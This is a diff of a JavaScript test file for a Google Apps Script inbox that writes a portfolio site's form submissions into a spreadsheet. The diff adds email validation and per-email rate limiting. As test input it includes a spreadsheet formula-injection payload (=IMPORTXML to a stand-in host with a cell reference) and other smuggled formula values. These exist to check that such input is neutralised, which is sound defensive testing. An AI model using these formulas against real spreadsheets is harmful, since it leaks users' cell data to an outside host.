@@ -10,11 +10,12 @@ const site = process.env.PORTFOLIO_URL ?? 'http://localhost:3000'
 const source = await readFile(new URL('./submit-inbox.gs', import.meta.url), 'utf8')
 function inbox() {
   const tab = rows => ({ getLastRow: () => rows.length, appendRow: row => rows.push([...row]) })
-  const rows = [], overflow = [], memory = {}, tabs = [tab(rows)]
+  const rows = [], overflow = [], memory = {}, cache = {}, tabs = [tab(rows)]
   const book = { getSheets: () => tabs, getSheetByName: () => tabs[1] ?? null, insertSheet: (_, at) => tabs[at] = tab(overflow) }
   const script = vm.createContext({
     console: { error() {} },
     ContentService: { MimeType: { JSON: 'json' }, createTextOutput: text => ({ setMimeType: () => text }) },
+    CacheService: { getScriptCache: () => ({ get: key => cache[key] ?? null, put: (key, value) => { cache[key] = value } }) },
     LockService: { getScriptLock: () => ({ waitLock() {}, releaseLock() {} }) },
     PropertiesService: { getScriptProperties: () => ({ getProperty: key => memory[key] ?? null, setProperty: (key, value) => { memory[key] = value } }) },
     SpreadsheetApp: { getActiveSpreadsheet: () => book },
@@ -22,19 +23,25 @@ function inbox() {
   })
   vm.runInContext(source, script)
   const post = contents => script.doPost({ postData: { contents } })
-  return { rows, overflow, post, sends: entry => JSON.parse(post(JSON.stringify({ text: 'hi', theme: 'dark', data: 'abc', ...entry }))).ok }
+  let n = 0
+  const answer = entry => JSON.parse(post(JSON.stringify({ text: 'hi', email: `n${n++}@x.test`, theme: 'dark', data: 'abc', ...entry })))
+  return { rows, overflow, post, answer, sends: entry => answer(entry).ok }
 }
 
 test('the inbox only takes entries, and never runs one as a formula', () => {
   const { rows, overflow, sends, post } = inbox()
-  assert.ok(sends({ text: '=IMPORTXML("https://x.test/?"&B2)' }))
-  assert.deepEqual(rows[1], ['2026-12-28', '\'=IMPORTXML("https://x.test/?"&B2)', 'https://defne.io/word2visual#poem-dark=abc'])
-  for (const bad of [{ text: ' ' }, { text: '\u200b\u{e0041}' }, { text: 5 }, { text: 'a'.repeat(1001) }, { theme: 'x"' }, { data: '"&B2' }, { data: 'a'.repeat(20001) }]) assert.equal(sends(bad), false)
-  assert.equal(post('not json'), '{"ok":false}')
+  assert.ok(sends({ text: '=IMPORTXML("https://x.test/?"&B2)', email: 'a@x.test' }))
+  assert.deepEqual(rows[1], ['2026-12-28', '\'=IMPORTXML("https://x.test/?"&B2)', 'https://defne.io/word2visual#poem-dark=abc', '\'a@x.test'])
+  for (const bad of [{ text: ' ' }, { text: '\u200b\u{e0041}' }, { text: 5 }, { text: 'a'.repeat(1001) }, { theme: 'x"' }, { email: undefined }, { email: 'me' }, { email: '=A1@x.test' }, { email: 'a@x.test, b@x.test' }, { data: '"&B2' }, { data: 'a'.repeat(20001) }]) assert.equal(sends(bad), false)
+  assert.equal(post('not json'), '{"ok":false,"later":false}')
   // what can't be seen is taken out
   assert.ok(sends({ text: 'h\u{e0041}i\u202e ❤️👩‍💻' }))
   assert.equal(rows[2][1], "'hi ❤️👩‍💻")
   assert.equal(rows.length, 3)
+  // five from one email, however it is written
+  const { answer } = inbox()
+  for (let i = 0; i < 5; i++) assert.ok(answer({ email: `Me+${i}@x.test` }).ok)
+  assert.deepEqual(answer({ email: 'me@x.test' }), { ok: false, later: true })
   // a flood fills the first tab, and somebody else's entry is still kept
   for (let i = 0; i < 400; i++) sends({})
   assert.equal(rows.length, 301)
@@ -72,6 +79,11 @@ test('an entry is sent once, and its link plays it back', { timeout: 90_000 }, a
   await page.mouse.move(40, 200)
   await page.mouse.move(60, 400, { steps: 5 })
 
+  // it needs an email
+  const email = page.getByLabel('Your email')
+  await button('send').click()
+  assert.ok(await email.evaluate(el => el.matches(':invalid:focus')))
+  await email.fill('me@x.test')
   // a failed try keeps the writing
   await button('send').click()
   await status.getByText('Couldn’t send it').waitFor()
@@ -81,6 +93,7 @@ test('an entry is sent once, and its link plays it back', { timeout: 90_000 }, a
   await status.getByText('Sent. Thank you.').waitFor()
   assert.equal(rows.length, 2)
   assert.equal(rows[1][1], "'" + text)
+  assert.equal(rows[1][3], "'me@x.test")
   assert.equal(await button('send').count(), 0)
 
   // the same words and mouse moves, from the link in the sheet
